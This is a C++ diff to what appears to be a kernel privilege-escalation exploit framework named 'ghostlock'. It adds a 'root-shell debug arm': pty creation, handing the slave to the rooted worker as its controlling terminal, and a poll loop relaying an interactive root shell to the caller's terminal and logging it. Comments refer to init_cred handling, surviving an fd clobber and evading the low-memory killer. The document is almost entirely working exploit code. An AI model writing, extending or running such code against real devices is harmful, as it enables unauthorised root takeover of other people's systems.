@@ -12,13 +12,66 @@
 #include "support/native_resource.hpp"
 
 #include <array>
+#include <poll.h>
 #include <sched.h>
 #include <signal.h>
 #include <sys/mman.h>
 #include <sys/resource.h>
+#include <termios.h>
 #include <cstring>
 
 namespace ghostlock::session::victim {
+    /* Root-shell debug arm: a CLI run may ask for an interactive root shell
+     * with no manager handoff (execute.sh --shell). The pty pair is created
+     * per victim spawn; the worker gets the slave as its controlling terminal
+     * and the parent relays the master to its own terminal. */
+    static bool root_shell_requested() {
+        const char *value = getenv("GHOSTLOCK_ROOT_SHELL");
+        return value != nullptr && value[0] == '1' && value[1] == '\0';
+    }
+
+    static bool create_root_shell_pty(VictimContext &p) {
+        p.pty_master.reset();
+        p.pty_slave.reset();
+        support::UniqueFd master(open("/dev/ptmx", O_RDWR | O_NOCTTY | O_CLOEXEC));
+        if (!master.valid()) {
+            pr_warning("root shell: /dev/ptmx failed errno=%d\n", errno);
+            return false;
+        }
+        int32_t unlock = 0;
+        if (ioctl(master.get(), TIOCSPTLCK, &unlock) != 0) {
+            pr_warning("root shell: TIOCSPTLCK failed errno=%d\n", errno);
+            return false;
+        }
+        int32_t ptn = 0;
+        if (ioctl(master.get(), TIOCGPTN, &ptn) != 0) {
+            pr_warning("root shell: TIOCGPTN failed errno=%d\n", errno);
+            return false;
+        }
+        char pts[32] = {};
+        snprintf(pts, sizeof(pts), "/dev/pts/%d", ptn);
+        support::UniqueFd slave(open(pts, O_RDWR | O_NOCTTY | O_CLOEXEC));
+        if (!slave.valid()) {
+            pr_warning("root shell: open %s failed errno=%d\n", pts, errno);
+            return false;
+        }
+        /* Both endpoints must survive the select route's low-fd clobber. */
+        const int32_t high_base =
+                static_cast<int32_t>(kernel::PSELECT_ROUTE_NFDS) + 64;
+        const int32_t high_master = fcntl(master.get(), F_DUPFD_CLOEXEC, high_base);
+        const int32_t high_slave = fcntl(slave.get(), F_DUPFD_CLOEXEC, high_base);
+        if (high_master < 0 || high_slave < 0) {
+            pr_warning("root shell: F_DUPFD failed errno=%d\n", errno);
+            if (high_master >= 0) close(high_master);
+            if (high_slave >= 0) close(high_slave);
+            return false;
+        }
+        p.pty_master.reset(high_master);
+        p.pty_slave.reset(high_slave);
+        pr_info("root shell: pty %s ready master=%d slave=%d\n", pts, high_master,
+                high_slave);
+        return true;
+    }
     /* rooted exits kfree the static init_cred (w2 stores it with no
  * get_cred). park forever, oom_score_adj -1000 so lmkd skips us. */
     static void park_child_process_forever(void) {
@@ -104,6 +157,7 @@ namespace ghostlock::session::victim {
         p.task_read.reset();
         p.cmd_write.reset();
         p.uid_read.reset();
+        p.pty_master.reset();
         setpgid(0, 0); /* own group; the parent kills the whole tree on timeout */
         fcntl(p.uid_write.get(), F_SETFD, FD_CLOEXEC); /* keep the probe pipe out of the
                                           * root shell / ksud chain */
@@ -207,6 +261,7 @@ namespace ghostlock::session::victim {
                 /* w2 rooted this task; park */
                 p.cmd_read.reset();
                 p.uid_write.reset();
+                p.pty_slave.reset(); /* the parked child never runs the root shell */
                 park_child_process_forever();
             } else if (cmd == 'G' || cmd == 'X') {
                 pr_info("handoff: root script path=%s\n", (config::runtime_config_snapshot().root_script_path.c_str()));
@@ -247,6 +302,17 @@ namespace ghostlock::session::victim {
          * whole chain (ksud late-load + module watch) and must survive the
          * exploit parent killing this group on timeout. */
             if (setsid() < 0) _exit(1);
+            if (p.pty_slave.valid()) {
+                /* Root-shell debug arm: make the pty slave the controlling
+                 * terminal so the root script's interactive shell has job
+                 * control and receives terminal signals. */
+                if (ioctl(p.pty_slave.get(), TIOCSCTTY, 0) != 0)
+                    pr_warning("root shell: TIOCSCTTY failed errno=%d\n", errno);
+                (void) dup2(p.pty_slave.get(), STDIN_FILENO);
+                (void) dup2(p.pty_slave.get(), STDOUT_FILENO);
+                (void) dup2(p.pty_slave.get(), STDERR_FILENO);
+                p.pty_slave.reset();
+            }
             errno = 0;
             support::UniqueFd probe(open(script_path.data(), O_RDONLY | O_CLOEXEC));
             pr_info("handoff: script open fd=%d errno=%d path=%s\n", probe.get(), errno,
@@ -261,9 +327,11 @@ namespace ghostlock::session::victim {
         if (worker < 0) {
             pr_warning("fork() for root shell failed errno=%d; parking rooted child\n", errno);
             p.uid_write.reset();
+            p.pty_slave.reset();
             park_child_process_forever();
         }
         /* the worker holds a fresh cred copy; this task holds the raw init_cred */
+        p.pty_slave.reset(); /* only the worker keeps the slave open */
         p.uid_write.reset();
         park_child_process_forever();
     }
@@ -303,6 +371,10 @@ namespace ghostlock::session::victim {
             /* The descriptors stay with the context: a retry resets them. */
             return -1;
         }
+        /* Root-shell debug arm: create a fresh pty pair per spawn. The child
+         * inherits the slave; the parent keeps the master and closes its slave
+         * copy below so the master sees EOF when the interactive shell exits. */
+        if (root_shell_requested() && !create_root_shell_pty(p)) return -1;
         pid_t child = fork();
         if (child < 0) return -1;
         if (child == 0) {
@@ -312,6 +384,7 @@ namespace ghostlock::session::victim {
         p.task_write.reset();
         p.cmd_read.reset();
         p.uid_write.reset();
+        p.pty_slave.reset();
         p.set_child(child);
         return child;
     }
@@ -542,5 +615,103 @@ namespace ghostlock::session::victim {
         }
         pr_warning("leaf dir probe ambiguous (len=%u c0=%02x)\n", (unsigned) len, c0);
         return 0;
+    }
+
+    static void relay_write_all(int32_t fd, const char *data, size_t len) {
+        size_t off = 0;
+        while (off < len) {
+            const ssize_t n = write(fd, data + off, len - off);
+            if (n > 0) {
+                off += static_cast<size_t>(n);
+                continue;
+            }
+            if (n < 0 && errno == EINTR) continue;
+            break;
+        }
+    }
+
+    /* Root-shell debug arm: relay the pty master to the caller's terminal
+     * (a controlling tty when there is one, else the CLI's saved terminal fd)
+     * until the interactive shell closes the slave. The outer terminal goes
+     * raw so the inner pty owns echo, line editing and signal keys; the
+     * session is also transcribed to <home>/root-shell.log. */
+    int32_t run_root_shell_relay(VictimContext &p) {
+        if (!p.pty_master.valid()) return 1;
+        int32_t in_fd = STDIN_FILENO;
+        int32_t out_fd = STDOUT_FILENO;
+        bool own_tty = false;
+        const int32_t tty = open("/dev/tty", O_RDWR | O_NOCTTY | O_CLOEXEC);
+        if (tty >= 0) {
+            in_fd = tty;
+            out_fd = tty;
+            own_tty = true;
+        } else {
+            const char *out_env = getenv("GHOSTLOCK_SHELL_OUT_FD");
+            if (out_env != nullptr && out_env[0] != '\0') {
+                const int32_t candidate = atoi(out_env);
+                if (candidate >= 3 && fcntl(candidate, F_GETFD) >= 0) out_fd = candidate;
+            }
+        }
+        struct termios saved{};
+        bool raw_set = false;
+        if (tcgetattr(in_fd, &saved) == 0) {
+            struct termios raw = saved;
+            cfmakeraw(&raw);
+            if (tcsetattr(in_fd, TCSANOW, &raw) == 0) raw_set = true;
+        }
+        struct winsize ws{};
+        if (ioctl(out_fd, TIOCGWINSZ, &ws) != 0 || ws.ws_row == 0) {
+            ws.ws_row = 24;
+            ws.ws_col = 80;
+            ws.ws_xpixel = 0;
+            ws.ws_ypixel = 0;
+        }
+        (void) ioctl(p.pty_master.get(), TIOCSWINSZ, &ws);
+        const std::string log_path =
+                config::runtime_config_snapshot().home_dir + "/root-shell.log";
+        support::UniqueFd logf(open(log_path.c_str(),
+                                    O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0644));
+        pr_info("root shell: relay started log=%s\n", log_path.c_str());
+        struct pollfd fds[2] = {
+            {.fd = p.pty_master.get(), .events = POLLIN, .revents = 0},
+            {.fd = in_fd, .events = POLLIN, .revents = 0},
+        };
+        char buf[4096];
+        int32_t rc = 0;
+        for (;;) {
+            const int32_t ready = poll(fds, 2, 200);
+            if (ready < 0) {
+                if (errno == EINTR) continue;
+                rc = 1;
+                break;
+            }
+            if (ready == 0) {
+                struct winsize now{};
+                if (ioctl(out_fd, TIOCGWINSZ, &now) == 0 && now.ws_row > 0 &&
+                    (now.ws_row != ws.ws_row || now.ws_col != ws.ws_col)) {
+                    ws = now;
+                    (void) ioctl(p.pty_master.get(), TIOCSWINSZ, &ws);
+                }
+                continue;
+            }
+            if ((fds[0].revents & (POLLIN | POLLHUP | POLLERR)) != 0) {
+                const ssize_t n = read(p.pty_master.get(), buf, sizeof(buf));
+                if (n <= 0) break; /* EIO once every slave copy is closed */
+                relay_write_all(out_fd, buf, static_cast<size_t>(n));
+                if (logf.valid())
+                    relay_write_all(logf.get(), buf, static_cast<size_t>(n));
+            }
+            if ((fds[1].revents & (POLLIN | POLLHUP | POLLERR)) != 0) {
+                const ssize_t n = read(in_fd, buf, sizeof(buf));
+                if (n <= 0) break; /* caller terminal closed */
+                relay_write_all(p.pty_master.get(), buf, static_cast<size_t>(n));
+                if (logf.valid())
+                    relay_write_all(logf.get(), buf, static_cast<size_t>(n));
+            }
+        }
+        if (raw_set) (void) tcsetattr(in_fd, TCSANOW, &saved);
+        if (own_tty) close(tty);
+        pr_info("root shell: relay ended rc=%d\n", rc);
+        return rc;
     }
 } // namespace ghostlock::session::victim
